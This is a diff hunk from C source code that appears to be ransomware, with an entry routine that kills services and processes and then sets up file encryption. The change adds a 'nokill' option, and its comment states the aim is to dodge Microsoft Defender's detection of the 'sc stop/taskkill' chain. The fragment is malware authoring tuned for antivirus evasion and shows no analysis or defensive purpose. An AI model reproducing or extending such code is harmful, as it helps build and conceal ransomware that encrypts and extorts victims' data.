@@ -330,7 +330,7 @@ void entry() {
 
     SetProcessShutdownParameters(0, 0);
     if (!argz_option(argc, argv, L"nopersist")) _unpersist();
-    _dec_kill();
+    if (!argz_option(argc, argv, L"nokill")) _dec_kill(); /* detection: Defender flags the sc stop/taskkill chain - skip when not needed */
 
     _mem_initialize();
     ECRYPT_init();
